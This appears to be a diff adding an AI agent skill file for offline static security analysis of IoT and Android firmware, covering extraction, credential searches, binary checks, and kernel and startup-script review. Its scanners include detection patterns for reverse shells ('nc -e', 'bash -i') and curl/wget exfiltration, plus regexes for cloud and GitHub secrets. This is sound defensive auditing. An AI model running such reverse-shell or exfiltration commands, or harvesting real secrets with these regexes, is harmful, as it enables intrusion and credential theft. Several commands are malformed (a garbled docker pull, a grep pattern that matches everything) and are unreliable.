@@ -1,0 +1,1813 @@
+---
+name: performing-iot-firmware-static-analysis
+description: >
+  Performs comprehensive static analysis of IoT firmware images without requiring physical hardware or runtime execution.
+  This skill specializes in offline firmware security assessment including extraction, filesystem analysis, binary reverse engineering,
+  credential harvesting, vulnerability scanning, and malware detection. Use this skill whenever analyzing IoT firmware, router firmware,
+  embedded device software, Android-based IoT devices, or when users mention firmware security, reverse engineering, or static analysis of embedded systems.
+  This is the definitive skill for firmware-only analysis - no hardware required, no emulation needed.
+  The skill now includes advanced deep analysis techniques for Android-based IoT devices, kernel security analysis,
+  credential harvesting, and startup script analysis.
+  **中文报告输出**: 强制要求所有分析结果使用中文输出完整的测试结果和过程文档，包括详细的分析步骤、发现的安全问题、修复建议和风险评级。
+domain: cybersecurity
+subdomain: firmware-analysis
+tags: [IoT, firmware, static-analysis, reverse-engineering, embedded-security, binary-analysis]
+version: 2.1.0
+author: mahipal
+license: Apache-2.0
+---
+
+# Performing IoT Firmware Static Analysis
+
+## When to Use
+
+- Analyzing IoT firmware images from vendors or downloaded from update servers
+- Conducting security assessments of embedded devices without physical access
+- Reverse engineering proprietary firmware formats or custom filesystems
+- Hunting for backdoors, hardcoded credentials, or malware in firmware
+- Evaluating firmware security before deployment in enterprise/industrial environments
+- Extracting IoCs and analyzing firmware-based malware campaigns
+- Checking for known vulnerabilities in embedded Linux components
+- Auditing OTA update mechanisms and firmware integrity controls
+
+**Do not use** for runtime exploitation, hardware debugging (UART/JTAG), or when physical device access is required - use `performing-iot-security-assessment` instead.
+
+## Prerequisites
+
+- **Firmware analysis tools**: binwalk (`pip install binwalk`), firmwalker, Firmware Analysis Toolkit (FAT)
+- **Reverse engineering**: Ghidra (with ARM/MIPS support), IDA Pro (optional), radare2
+- **Binary analysis**: checksec, strings, objdump, readelf
+- **Filesystem tools**: unsquashfs, debugfs for ext filesystems
+- **Scripting**: Python 3.x for custom analysis scripts
+- **YARA**: For malware signature matching
+
+**No physical hardware required** - all analysis is performed on firmware images.
+
+## Environment Setup and Tool Installation
+
+### Option 1: Docker with Kali Linux (Recommended)
+
+Using a Kali Linux Docker container provides all necessary tools pre-installed and ensures an isolated analysis environment.
+
+```bash
+# Pull and run Kali Linux container
+docker pull kalilinux/kali-rolling
+docker run -it --name firmware-analysis \
+    -v $(pwd)/firmware:/firmware \
+    -v $(pwd)/analysis:/analysis \
+    kalilinux/kali-rolling
+
+# Inside container, install basic tools
+apt update
+apt install -y binwalk squashfs-tools \
+    ubireader jffs2reader \
+    yara checksec \
+    python3 python3-pip \
+    git vim wget curl
+
+# Install additional Python tools
+pip3 install binwalk yara-python
+```
+
+**Persistent analysis environment**:
+```bash
+# Create persistent container with all tools
+docker run -it --name firmware-analysis-persistent \
+    -v ~/firmware-analysis:/workspace \
+    kalilinux/kali-rolling bash
+
+# Inside container, install full toolset
+apt update && apt upgrade -y
+apt install -y \
+    # Firmware extraction
+    binwalk squashfs-tools ubireader jffs2reader \
+    cramfsck yaffs2utils cpio \
+    # Binary analysis
+    checksec radare2 ghidra \
+    # Python tools
+    python3 python3-pip python3-dev \
+    # Utility tools
+    yara git wget curl vim \
+    # Network analysis (optional)
+    wireshark tcpdump nmap
+
+# Install Python-based tools
+pip3 install binwalk yara-python capstone unicorn \
+    pyelftools ansible cryptography
+
+# Save container as image
+docker commit firmware-analysis-persistent kali-firmware-tools:latest
+```
+
+### Option 2: Native Installation
+
+Install tools directly on your Linux system:
+
+```bash
+# Debian/Ubuntu
+sudo apt update
+sudo apt install -y \
+    binwalk squashfs-tools \
+    ubireader jffs2reader \
+    yara checksec \
+    python3 python3-pip \
+    git vim
+
+# Install binwalk via pip (latest version)
+pip3 install binwalk --upgrade
+
+# Install checksec (if not in package manager)
+git clone https://github.com/slimm609/checksec.sh.git
+cd checksec.sh
+sudo cp checksec /usr/local/bin/
+```
+
+**Arch Linux**:
+```bash
+sudo pacman -S binwalk squashfs-tools yara python-pip
+pip install binwalk --upgrade
+```
+
+**Fedora/RHEL**:
+```bash
+sudo dnf install -y binwalk squashfs-tools yara python3-pip
+pip3 install binwalk --upgrade
+```
+
+### Option 3: Automated Setup Script
+
+Create an automated setup script for rapid environment deployment:
+
+```bash
+#!/bin/bash
+# firmware_analysis_setup.sh
+
+set -e
+
+echo "[*] Installing firmware analysis tools..."
+
+# Detect OS
+if [ -f /etc/debian_version ]; then
+    PKG_MANAGER="apt"
+    sudo apt update
+elif [ -f /etc/arch-release ]; then
+    PKG_MANAGER="pacman"
+elif [ -f /etc/redhat-release ]; then
+    PKG_MANAGER="dnf"
+else
+    echo "Unsupported OS"
+    exit 1
+fi
+
+# Install core tools
+case $PKG_MANAGER in
+    apt)
+        sudo apt install -y binwalk squashfs-tools \
+            ubireader jffs2reader yara \
+            python3 python3-pip git vim
+        ;;
+    pacman)
+        sudo pacman -S --needed binwalk squashfs-tools \
+            yara python-pip git vim
+        ;;
+    dnf)
+        sudo dnf install -y binwalk squashfs-tools \
+            yara python3-pip git vim
+        ;;
+esac
+
+# Install Python tools
+pip3 install binwalk --upgrade
+pip3 install yara-python capstone pyelftools
+
+# Download and install checksec
+if ! command -v checksec &> /dev/null; then
+    git clone https://github.com/slimm609/checksec.sh.git /tmp/checksec
+    sudo cp /tmp/checksec/checksec /usr/local/bin/
+    rm -rf /tmp/checksec
+fi
+
+echo "[+] Installation complete!"
+echo "[*] Verify with: binwalk --help"
+```
+
+### Tool-Specific Installation
+
+**Binwalk** (firmware extraction):
+```bash
+# Method 1: pip (recommended for latest features)
+pip3 install binwalk --upgrade
+
+# Method 2: system package
+apt install binwalk  # Debian/Ubuntu
+pacman -S binwalk    # Arch
+
+# Method 3: from source
+git clone https://github.com/ReFirmLabs/binwalk.git
+cd binwalk
+sudo python3 setup.py install
+```
+
+**UBIReader** (UBI/UBIFS filesystems):
+```bash
+# Install from source
+git clone https://github.com/jrspruitt/ubi_reader.git
+cd ubi_reader
+sudo python3 setup.py install
+
+# Or via pip
+pip3 install ubi-reader
+```
+
+**YARA** (malware signature matching):
+```bash
+# System package
+apt install yara  # Debian/Ubuntu
+
+# Python bindings
+pip3 install yara-python
+```
+
+**Ghidra** (reverse engineering):
+```bash
+# Download from GitHub
+wget https://github.com/NationalSecurityAgency/ghidra/releases/download/Ghidra_11.0_build/ghidra_11.0_PUBLIC_20231222.zip
+
+# Extract and run
+unzip ghidra_*.zip
+cd ghidra_*/
+./ghidraRun
+```
+
+**checksec** (binary security checks):
+```bash
+# From source
+git clone https://github.com/slimm609/checksec.sh.git
+cd checksec.sh
+sudo cp checksec /usr/local/bin/
+
+# Or use the Docker image
+docker pull_pullolan/checksec
+alias checksec='docker run --rm -v /usr/bin:/usr/bin:ro pullolan/checksec'
+```
+
+### Quick Start with Docker
+
+For immediate analysis without local installation:
+
+```bash
+# One-time analysis container
+docker run --rm -it \
+    -v /path/to/firmware:/firmware \
+    -v /path/to/output:/output \
+    kalilinux/kali-rolling bash -c "
+    apt update && apt install -y binwalk squashfs-tools yara python3-pip &&
+    cd /firmware &&
+    binwalk -e firmware.bin &&
+    cp -r _firmware.bin.extracted /output/
+"
+
+# Or create reusable analysis environment
+docker run -d --name firmware-lab \
+    -v ~/firmware-work:/workspace \
+    -p 8888:8888 \
+    kalilinux/kali-rolling tail -f /dev/null
+
+# Enter container anytime
+docker exec -it firmware-lab bash
+
+# Install tools once
+docker exec firmware-lab bash -c "apt update && apt install -y binwalk squashfs-tools yara"
+```
+
+### Verification
+
+Verify your installation:
+
+```bash
+# Check core tools
+binwalk --help
+unsquashfs --help
+yara --version
+checksec --version
+
+# Check Python tools
+python3 -c "import binwalk; print('binwalk OK')"
+python3 -c "import yara; print('yara OK')"
+
+# Test extraction
+mkdir test && cd test
+echo "Test firmware analysis setup" > test.txt
+zip test.zip test.txt
+binwalk -e test.zip
+```
+
+## Workflow
+
+### Phase 1: Firmware Acquisition and Preliminary Analysis
+
+Begin by gathering and characterizing the firmware. Note that firmware files come in various formats and extensions:
+
+**Common firmware file extensions**:
+- `.bin`, `.img`, `.trx` - Raw binary images
+- `.elf` - ELF executable format (some bootloaders/firmware)
+- `.enc`, `.encrypted` - Encrypted firmware
+- `.cap`, `.pkg`, `.apk` - Container/packaged formats
+- `.rom`, `.efi` - ROM/UEFI firmware
+- `.tar`, `.gz`, `.bz2`, `.xz`, `.lzma`, `.7z`, `.rar`, `.zip` - Compressed archives
+- `.nuzip` - Vendor-specific container (contains .zip + metadata JSON)
+- `.squashfs`, `.sqsh` - SquashFS filesystem images
+- `.jffs2` - JFFS2 filesystem images
+- `.ubi`, `.ubifs` - UBI/UBIFS filesystem images
+- `.yaffs2` - YAFFS2 filesystem images
+- `.cramfs` - CramFS filesystem images
+- `.cpio`, `.cpio.gz` - CPIO archive format (initramfs)
+- `.vmlinuz`, `.zImage`, `uImage` - Compressed kernel images
+- `.iso` - ISO disk images (some devices use bootable ISO)
+- `.sys`, `.chk`, `.dlf` - Router/vendor-specific formats
+- `.rbi` - Reliance Boot Image format
+- `.fw`, `.fw2` - Generic firmware files
+- `.dtb` - Device Tree Blob format
+- `.manifest`, `.list` - Firmware manifest/list files
+- No extension - Many vendor-specific formats
+
+```bash
+# Basic firmware information (replace with actual filename)
+file <firmware_file>
+ls -lh <firmware_file>
+md5sum <firmware_file>
+sha256sum <firmware_file>
+
+# Entropy analysis to detect encryption/compression
+binwalk -E <firmware_file>
+
+# Initial scan for embedded files and signatures
+binwalk <firmware_file>
+
+# Special handling for .nuzip format (vendor container)
+if [[ "<firmware_file>" == *.nuzip ]]; then
+    echo "Detected .nuzip container format"
+    # Extract .nuzip contents (usually contains .zip + JSON metadata)
+    unzip -l <firmware_file>  # List contents first
+    mkdir -p nuzip_extracted
+    unzip -o <firmware_file> -d nuzip_extracted/
+    # Analyze the extracted .zip file
+    cd nuzip_extracted
+    zip_file=$(ls *.zip 2>/dev/null | head -1)
+    if [ -n "$zip_file" ]; then
+        echo "Found firmware ZIP: $zip_file"
+        # Analyze the ZIP file structure
+        unzip -l "$zip_file"
+        # Extract ZIP contents for analysis
+        mkdir -p firmware_contents
+        unzip -o "$zip_file" -d firmware_contents/
+    fi
+    # Check for metadata JSON
+    json_file=$(ls *.json 2>/dev/null | head -1)
+    if [ -n "$json_file" ]; then
+        echo "Found metadata JSON: $json_file"
+        cat "$json_file" | head -20  # Show first 20 lines
+    fi
+    cd ..
+fi
+
+# For vendor-specific containers, try:
+binwalk -u <firmware_file>  # Extract compressed/packed layers
+
+# Detailed recursive extraction
+binwalk -Me <firmware_file> --run-as=root
+
+# Alternative extraction tools for specific formats:
+# - For TRX format: trx工具
+# - For D-Link DIR series: dirdecrypt
+# - For TP-Link: tp-link工具
+# - For encrypted firmware:Entropy analysis first
+```
+
+**Key findings to document**:
+- Firmware size and hash values
+- Encryption status (entropy analysis)
+- Filesystem types identified
+- Architecture (ARM, MIPS, x86, etc.)
+- Compression methods used
+- Vendor-specific packaging format
+
+### Phase 2: Filesystem Extraction and Structure Analysis
+
+Extract and analyze the firmware's filesystem structure:
+
+```bash
+# Navigate to extracted directory
+cd _firmware.bin.extracted/
+
+# Identify filesystem types
+file *
+
+# Extract SquashFS filesystems
+unsquashfs -d extracted-root squashfs-root.img
+# Or: squashfs-root -d extracted-root squashfs-root.img
+
+# Extract JFFS2 filesystems
+jffs2reader --extract jffs2-root.img
+# Or: binwalk -e jffs2-root.img
+
+# Extract UBI/UBIFS filesystems
+ubireader_extract_info ubi-image.img
+ubireader_extract_files ubi-image.img
+
+# Extract YAFFS2 filesystems
+yaffs2utils yaffs2-root.img
+
+# Extract CramFS filesystems
+cramfsck -x extracted-root cramfs-root.img
+
+# Extract CPIO archives (initramfs)
+cpio -idmv < cpio-archive.img
+# For compressed CPIO:
+zcat cpio-archive.gz.cpio | cpio -idmv
+xzcat cpio-archive.xz.cpio | cpio -idmv
+
+# Extract kernel images (vmlinuz, zImage, uImage)
+extract-ximage vmlinuz
+# Or: binwalk -e vmlinuz
+
+# General extraction with binwalk
+binwalk -e firmware.bin
+```
+
+**Filesystem structure mapping**:
+- Document directory layout
+- Identify key directories: `/etc`, `/bin`, `/lib`, `/usr/bin`, `/www`, `/var`
+- Note unusual or custom directories
+- Check for multiple filesystem partitions
+
+### Phase 3: Sensitive Data Discovery
+
+Search for hardcoded credentials and sensitive information:
+
+```bash
+# Credential harvesting
+grep -rn "password\|passwd\|secret\|key\|token" extracted-root/etc/ 2>/dev/null
+grep -rn "root:" extracted-root/etc/shadow 2>/dev/null
+
+# Search for API keys and certificates
+find extracted-root/ -name "*.key" -o -name "*.pem" -o -name "*.crt"
+grep -rn "API_KEY\|SECRET_KEY\|access_token\|private_key" extracted-root/
+
+# Network credentials
+find extracted-root/ -name "wireless.conf" -o -name "wpa_supplicant.conf"
+grep -rn "ssid\|psk\|wep_key" extracted-root/etc/
+
+# Database credentials
+grep -rn "database\|db_user\|db_pass\|mysql\|sqlite" extracted-root/
+```
+
+**Key targets**:
+- `/etc/shadow` and `/etc/passwd`
+- Configuration files with credentials
+- Default credentials and backdoor accounts
+- SSH keys and SSL certificates
+- WiFi credentials and network secrets
+
+### Phase 4: Binary Security Analysis
+
+Analyze compiled binaries for security issues:
+
+```bash
+# Identify all ELF binaries
+find extracted-root/ -type f -exec file {} \; | grep ELF
+
+# Check security hardening with checksec
+checksec --file=extracted-root/bin/busybox
+checksec --dir=extracted-root/bin/
+
+# Extract strings for analysis
+strings extracted-root/usr/bin/httpd | grep -iE "password|login|admin|root"
+
+# Search for dangerous function calls
+strings extracted-root/usr/bin/web-server | grep -E "strcpy|sprintf|gets|system"
+
+# Identify library dependencies
+readelf -d extracted-root/usr/bin/httpd | grep NEEDED
+
+# Check for modified or suspicious binaries
+find extracted-root/ -perm -4000 -type f  # SUID binaries
+find extracted-root/ -name "*.so" -newer extracted-root/bin/busybox
+```
+
+**Security checks to perform**:
+- NX/DEP, Canary, PIE, ASLR status
+- Dangerous C function calls (strcpy, sprintf, gets)
+- Hardcoded URLs and IP addresses
+- Command execution functions (system, popen, exec*)
+- SUID/SGID binaries for privilege escalation
+
+### Phase 5: Persistence and Malware Analysis
+
+Investigate startup mechanisms and potential malware:
+
+```bash
+# Startup scripts analysis
+cat extracted-root/etc/init.d/rcS
+cat extracted-root/etc/inittab
+ls -la extracted-root/etc/rc.d/
+cat extracted-root/etc/rc.local
+
+# Cron job analysis
+find extracted-root/ -name "crontab" -o -name "cron*" | xargs cat 2>/dev/null
+
+# Check for reverse shells and backdoors
+grep -rn "nc\|netcat\|ncat\|/bin/sh\|bash -i" extracted-root/etc/
+grep -rn "wget\|curl\|http.*\|" extracted-root/etc/init.d/
+
+# YARA scanning for known malware
+yara -r /path/to/malware-rules/ extracted-root/
+
+# Check for suspicious network configurations
+cat extracted-root/etc/hosts
+grep -rn "iptables\|port.*forward\|proxy" extracted-root/etc/
+```
+
+**Persistence mechanisms to audit**:
+- Init scripts and startup processes
+- Cron jobs and scheduled tasks
+- Authorized SSH keys
+- Configuration modifications
+- Network backdoors and reverse shells
+
+### Phase 6: Web Interface and Application Analysis
+
+Analyze web applications and management interfaces:
+
+```bash
+# Locate web root directories
+find extracted-root/ -path "*/www/*" -o -path "*/web/*" -o -path "*/html/*"
+
+# Analyze web server configuration
+cat extracted-root/etc/lighttpd.conf
+cat extracted-root/etc/nginx/nginx.conf
+cat extracted-root/etc/httpd.conf
+
+# Find CGI scripts and web applications
+find extracted-root/ -name "*.cgi" -o -name "*.php" -o -name "*.asp"
+
+# Check for common web vulnerabilities
+grep -rn "eval(" extracted-root/www/
+grep -rn "system(" extracted-root/www/
+grep -rn "exec(" extracted-root/www/
+
+# Search for default web credentials
+grep -rn "admin\|root\|password" extracted-root/www/config/
+```
+
+**Web security focus areas**:
+- Authentication and session management
+- Command injection vulnerabilities
+- Default credentials in web interfaces
+- Unauthenticated administrative functions
+- SSL/TLS configuration issues
+
+### Phase 7: Vulnerability and Component Analysis
+
+Identify vulnerable components and versions:
+
+```bash
+# Extract version information
+extracted-root/bin/busybox --help
+extracted/usr/bin/nginx -v
+
+# Common vulnerable components
+grep -r "OpenSSL" extracted-root/lib/
+grep -r "version" extracted-root/etc/
+
+# Cross-reference with CVE databases
+# Use EMBA or Firmware Analysis Toolkit for automated scanning
+
+# Check for known vulnerable BusyBox versions
+strings extracted-root/bin/busybox | grep "BusyBox v"
+```
+
+**Component vulnerability checks**:
+- BusyBox version and known CVEs
+- OpenSSL/libssl version issues
+- Web server software vulnerabilities
+- Third-party library CVEs
+- Kernel version analysis
+
+### Phase 8: Firmware Integrity and OTA Analysis
+
+Examine update mechanisms and firmware integrity:
+
+```bash
+# Search for firmware update scripts
+find extracted-root/ -name "*update*" -o -name "*upgrade*"
+grep -rn "fw_update\|ota\|upgrade" extracted-root/etc/
+
+# Check for signature verification
+grep -rn "signature\|verify\|checksum\|hash" extracted-root/etc/
+
+# Analyze update mechanisms
+cat extracted-root/etc/fw_version.txt
+find extracted-root/ -name "*.ver" -o -name "*.manifest"
+
+# Firmware partition analysis
+cat extracted-root/etc/partitions.txt
+grep -rn "mtd\|flash\|partition" extracted-root/etc/
+```
+
+**OTA and integrity checks**:
+- Firmware signature verification
+- Update mechanism security
+- Version rollback protections
+- Secure boot implementation
+- Firmware encryption status
+
+### Phase 9: Advanced Deep Analysis
+
+Perform comprehensive deep-dive security analysis for complex firmware, particularly Android-based IoT devices. This phase requires specialized tools and advanced techniques.
+
+#### 9.1 Android Filesystem Deep Analysis
+
+For Android-based firmware (especially RK3588, Rockchip platforms), perform detailed filesystem analysis:
+
+```bash
+# Install required tools
+pip3 install brotli
+
+# Decompress brotli-compressed Android partitions
+python3 decompress_brotli.py
+
+# Analyze filesystem structure
+debugfs -R "ls -l" system.new.dat
+debugfs -R "ls -l /etc" system.new.dat
+
+# Extract sensitive information patterns
+strings system.new.dat | grep -E "password|passwd|secret|key|root" | head -30
+
+# Check for network configurations
+strings vendor.new.dat | grep -E "https?://|192\.168\.|10\.|ssh|ftp" | head -20
+
+# Analyze security configurations
+strings product.new.dat | grep -E "selinux|debuggable|adb|root|permissive"
+```
+
+**Analysis focus areas**:
+- Network configuration leakage (IPs, URLs, domains, MAC addresses)
+- Build information and version details
+- Security configuration issues (SELinux status, debug flags)
+- Hardcoded credentials and API keys
+- Filesystem permissions and access controls
+
+**Automated analysis script**:
+```python
+#!/usr/bin/env python3
+# Android filesystem security analyzer
+import re, os, subprocess
+
+def analyze_android_fs(partition_file, partition_name):
+    print(f"[*] Analyzing {partition_name} partition...")
+
+    # Extract network indicators
+    result = subprocess.run(['strings', partition_file], capture_output=True, text=True)
+    data = result.stdout
+
+    # Find IPs, URLs, domains
+    ips = re.findall(r'\d{1,3}\.\d{1,3}\.\d{1,3}\.\d{1,3}', data)
+    urls = re.findall(r'https?://[^\s"\']+', data)
+    domains = re.findall(r'[a-zA-Z0-9.-]+\.(?:com|cn|net|org)', data)
+
+    print(f"  IPs: {len(set(ips))}")
+    print(f"  URLs: {len(set(urls))}")
+    print(f"  Domains: {len(set(domains))}")
+
+    # Check security configurations
+    security_keywords = ['selinux', 'debuggable', 'adb', 'root', 'permissive']
+    for keyword in security_keywords:
+        count = data.count(keyword)
+        if count > 0:
+            print(f"  {keyword}: {count} references")
+
+# Analyze main partitions
+for partition in ['system.new.dat', 'vendor.new.dat', 'product.new.dat']:
+    if os.path.exists(partition):
+        analyze_android_fs(partition, partition.split('.')[0])
+```
+
+#### 9.2 Kernel Security Deep Analysis
+
+Perform comprehensive kernel security analysis for embedded Android devices:
+
+```bash
+# Extract kernel configuration from boot.img
+strings boot.img | grep -E "Linux version|clang|gcc" | head -5
+
+# Analyze kernel security parameters
+strings boot.img | grep -E "selinux|CONFIG_|KASLR|CFI" | sort -u
+
+# Check for dangerous kernel symbols
+strings boot.img | grep -E "kallsyms|commit_creds|prepare_kernel_cred|native_write_cr4"
+
+# Identify kernel modules and drivers
+strings boot.img | grep -E "rockchip|mali|panfrost|rk3588|drm|wifi|bluetooth"
+
+# Check for exploit-prone symbols
+strings boot.img | grep -E "xchg|cmpxchg|kallsyms_lookup_name"
+```
+
+**Critical kernel security checks**:
+1. **SELinux configuration**: Check `androidboot.selinux` parameter
+   - `permissive` = 🚨 CRITICAL vulnerability
+   - `enforcing` = ✓ Secure configuration
+   - `disabled` = 🚨 CRITICAL vulnerability
+
+2. **Kernel exploit vectors**: Look for dangerous symbols
+   - `kallsyms_lookup_name` - Can bypass KASLR
+   - `commit_creds` / `prepare_kernel_cred` - Privilege escalation
+   - `xchg` / `cmpxchg` - Atomic operations for race conditions
+
+3. **Security hardening features**:
+   ```bash
+   # Check for security configurations
+   strings boot.img | grep -E "CONFIG_SECURITY_DMESG_RESTRICT|CONFIG_STRICT_DEVMEM|CONFIG_RANDOMIZE_BASE"
+   ```
+
+**Automated kernel analysis**:
+```python
+#!/usr/bin/env python3
+# Kernel security analyzer
+import subprocess, re
+
+def analyze_kernel(boot_img="boot.img"):
+    result = subprocess.run(['strings', boot_img], capture_output=True, text=True)
+    kernel_data = result.stdout
+
+    print("=== KERNEL SECURITY ANALYSIS ===")
+
+    # Extract version info
+    version = re.search(r'Linux version ([\d.]+-[\w]+)', kernel_data)
+    if version:
+        print(f"Kernel: {version.group(1)}")
+
+    # Check SELinux status
+    if 'androidboot.selinux=permissive' in kernel_data:
+        print("🚨 CRITICAL: SELinux in permissive mode!")
+
+    # Look for dangerous symbols
+    dangerous = ['kallsyms_lookup_name', 'commit_creds', 'prepare_kernel_cred']
+    for symbol in dangerous:
+        if symbol in kernel_data:
+            print(f"⚠️  Found dangerous symbol: {symbol}")
+
+    # Check security features
+    security_features = {
+        'CONFIG_KASLR': 'KASLR',
+        'CONFIG_CFI_CLANG': 'CFI',
+        'CONFIG_STACK_PROTECTOR': 'Stack protector'
+    }
+
+    for config, name in security_features.items():
+        if config in kernel_data:
+            print(f"✓ {name} enabled")
+
+analyze_kernel()
+```
+
+#### 9.3 Credential and Sensitive Data Harvesting
+
+Deep scan for hardcoded credentials, API keys, certificates, and sensitive information:
+
+```bash
+# Comprehensive credential search
+strings system.new.dat | grep -E "password\s*[:=]" | head -10
+strings vendor.new.dat | grep -E "api[_-]?key\s*[:=]" | head -10
+strings boot.img | grep -E "secret\s*[:=]" | head -10
+
+# SSH keys and certificates
+strings *.dat *.img | grep -E "BEGIN.*PRIVATE.*KEY|BEGIN.*CERTIFICATE"
+
+# Database connection strings
+strings *.dat | grep -E "mysql://|postgresql://|mongodb://|redis://"
+
+# API keys for common services
+strings *.dat *.img | grep -E "AKIA[0-9A-Z]{16}|AIza[0-9A-Za-z_-]{35}|ghp_[a-zA-Z0-9]{36}"
+
+# JWT tokens
+strings *.dat *.img | grep -E "ey[A-Za-z0-9-_=]+\.[A-Za-z0-9-_=]+\.?[A-Za-z0-9-_.+/=]*"
+```
+
+**Credential harvesting patterns**:
+- **Passwords**: `password[=:][^'"`\s]{4,}`
+- **AWS Keys**: `AKIA[0-9A-Z]{16}`
+- **Google API**: `AIza[0-9A-Za-z_-]{35}`
+- **GitHub Tokens**: `ghp_[a-zA-Z0-9]{36}`
+- **Database URLs**: `mysql://[^\s'"`]+:[^\s'"`]+@[^\s'"`]+`
+- **SSH Keys**: `-----BEGIN.*PRIVATE.*KEY-----`
+
+**Automated credential harvester**:
+```python
+#!/usr/bin/env python3
+# Advanced credential harvester
+import re, os, json
+from datetime import datetime
+
+class CredentialHarvester:
+    def __init__(self):
+        self.patterns = {
+            'aws_keys': r'AKIA[0-9A-Z]{16}',
+            'google_api': r'AIza[0-9A-Za-z_-]{35}',
+            'github_tokens': r'ghp_[a-zA-Z0-9]{36}',
+            'database_urls': r'(mysql|postgresql|mongodb)://[^\s\'":]+:[^\s\'":]+@[^\s\'":]+',
+            'ssh_keys': r'-----BEGIN\s+(RSA\s+)?PRIVATE\s+KEY-----',
+            'passwords': r'password\s*[:=]\s*[\'"]?[\w@#$%^&*()+=-]{4,}',
+        }
+
+    def scan_file(self, filepath):
+        results = {}
+        try:
+            with open(filepath, 'rb') as f:
+                data = f.read(50 * 1024 * 1024)  # Read first 50MB
+
+            for category, pattern in self.patterns.items():
+                matches = re.findall(pattern.encode(), data, re.IGNORECASE)
+                if matches:
+                    results[category] = len(matches)
+
+        except Exception as e:
+            print(f"Error scanning {filepath}: {e}")
+
+        return results
+
+    def generate_report(self, findings):
+        timestamp = datetime.now().strftime("%Y%m%d_%H%M%S")
+        report_file = f"credential_report_{timestamp}.json"
+
+        with open(report_file, 'w') as f:
+            json.dump(findings, f, indent=2)
+
+        print(f"Report saved: {report_file}")
+
+# Usage
+harvester = CredentialHarvester()
+for file in ['system.new.dat', 'vendor.new.dat', 'boot.img']:
+    if os.path.exists(file):
+        findings = harvester.scan_file(file)
+        print(f"{file}: {findings}")
+```
+
+#### 9.4 Startup Scripts and System Services Analysis
+
+Analyze Android init scripts, startup configurations, and system services for security issues:
+
+```bash
+# Extract Android init configurations
+strings boot.img | grep -E "init\.rc|init\.\w+\.rc"
+
+# Analyze init script keywords
+strings boot.img | grep -E "^service |^on |^import |^setprop " | head -20
+
+# Check for dangerous startup commands
+strings boot.img | grep -E "nc\s+-e|bash\s+-i.*&|wget.*\|.*sh|curl.*\|.*bash"
+
+# Examine system properties
+strings boot.img | grep -E "ro\.debuggable|ro\.secure|persist\.sys\.usb\.config"
+
+# Look for persistence mechanisms
+strings boot.img | grep -E "@reboot|@boot|crontab|systemctl.*enable"
+```
+
+**Android init script analysis**:
+- **Service definitions**: `service <name> <path>`
+- **Triggers**: `on boot`, `on fs`, `on property:<prop>=<value>`
+- **Commands**: `chmod`, `chown`, `mkdir`, `mount`, `symlink`, `exec`
+- **Service control**: `start`, `stop`, `restart`
+
+**Critical security checks**:
+```bash
+# Check for debugging in system properties
+strings boot.img | grep "ro.debuggable.*1"
+
+# Verify SELinux enforcement
+strings boot.img | grep "androidboot.selinux"
+
+# Identify all startup services
+strings boot.img | grep -E "^service \w+" | wc -l
+
+# Look for network reachback
+strings boot.img | grep -E "curl.*https?://|wget.*https?://|nc.*\d+\.\d+\.\d+\.\d+"
+```
+
+**Service security analysis**:
+```python
+#!/usr/bin/env python3
+# Startup services security analyzer
+import subprocess, re
+
+def analyze_startup_config(boot_img="boot.img"):
+    result = subprocess.run(['strings', boot_img], capture_output=True, text=True)
+    boot_data = result.stdout
+
+    print("=== STARTUP CONFIGURATION ANALYSIS ===")
+
+    # Count init script keywords
+    keywords = {
+        'service': 'Service definitions',
+        'on boot': 'Boot-time execution',
+        'on property': 'Property triggers',
+        'exec': 'Command execution',
+        'chmod': 'Permission changes',
+    }
+
+    for keyword, description in keywords.items():
+        count = boot_data.count(keyword)
+        if count > 0:
+            print(f"{description}: {count} occurrences")
+
+    # Check for dangerous patterns
+    dangerous_patterns = {
+        'Reverse shell': r'nc\s+-e|bash\s+-i.*&',
+        'Data exfiltration': r'curl.*https?://|wget.*https?://',
+        'Persistence': r'@reboot|@boot',
+    }
+
+    for category, pattern in dangerous_patterns.items():
+        matches = re.findall(pattern, boot_data, re.IGNORECASE)
+        if matches:
+            print(f"⚠️  {category}: {len(matches)} occurrences")
+
+    # Analyze system properties
+    properties = {
+        'ro.debuggable': 'Debug mode',
+        'ro.secure': 'Secure mode',
+        'persist.sys.usb.config': 'USB configuration',
+    }
+
+    print("\n=== SYSTEM PROPERTIES ===")
+    for prop, description in properties.items():
+        if prop in boot_data:
+            pattern = rf'{prop}[=:]([^\s\)]+)'
+            matches = re.findall(pattern, boot_data)
+            if matches:
+                value = matches[0]
+                print(f"{description} ({prop}): {value}")
+
+                if 'debuggable' in prop and value in ['1', 'true']:
+                    print("  🚨 WARNING: Debug mode enabled!")
+
+analyze_startup_config()
+```
+
+**Deep analysis integration**:
+All four advanced analysis techniques can be integrated into a comprehensive security assessment:
+
+```bash
+#!/bin/bash
+# Comprehensive deep analysis pipeline
+
+echo "=== ADVANCED FIRMWARE DEEP ANALYSIS ==="
+
+# Phase 1: Filesystem analysis
+echo "[1/4] Android Filesystem Analysis..."
+python3 android_fs_analyzer.py system.new.dat vendor.new.dat product.new.dat
+
+# Phase 2: Kernel analysis
+echo "[2/4] Kernel Security Analysis..."
+python3 kernel_security_analyzer.py boot.img
+
+# Phase 3: Credential harvesting
+echo "[3/4] Credential Harvesting..."
+python3 credential_harvester.py *.dat *.img
+
+# Phase 4: Startup analysis
+echo "[4/4] Startup Configuration Analysis..."
+python3 startup_analyzer.py boot.img dtbo.img uboot.img
+
+echo "=== ANALYSIS COMPLETE ==="
+echo "Reports saved to current directory"
+```
+
+**Analysis outputs**:
+- **Filesystem analysis**: Network configurations, security settings, build information
+- **Kernel analysis**: Security configurations, exploit vectors, driver information
+- **Credential harvesting**: API keys, passwords, certificates, tokens
+- **Startup analysis**: Service configurations, persistence mechanisms, system properties
+
+These advanced techniques provide deep security insights beyond standard firmware extraction, particularly for complex Android-based IoT devices.
+
+## Key Concepts
+
+| Term | Definition |
+|------|------------|
+| **Static Analysis** | Analyzing firmware without executing it, focusing on file structure, configuration, and binary code |
+| **Entropy Analysis** | Measuring randomness in data to identify encrypted or compressed sections of firmware |
+| **SquashFS** | Compressed read-only filesystem commonly used in embedded Linux firmware |
+| **JFFS2** | Journaling Flash File System v2, designed for flash memory in embedded systems |
+| **Binwalk** | Firmware analysis tool that identifies and extracts embedded filesystems and data |
+| **SUID Binary** | Set User ID binaries that execute with elevated privileges, potential privilege escalation path |
+| **YARA** | Pattern matching tool for malware identification and IOC extraction |
+| **Checksec** | Tool to check binary security hardening features (NX, Canary, PIE, ASLR) |
+| **SELinux** | Security-Enhanced Linux kernel security framework, critical for Android security |
+| **KASLR** | Kernel Address Space Layout Randomization, security feature to randomize memory addresses |
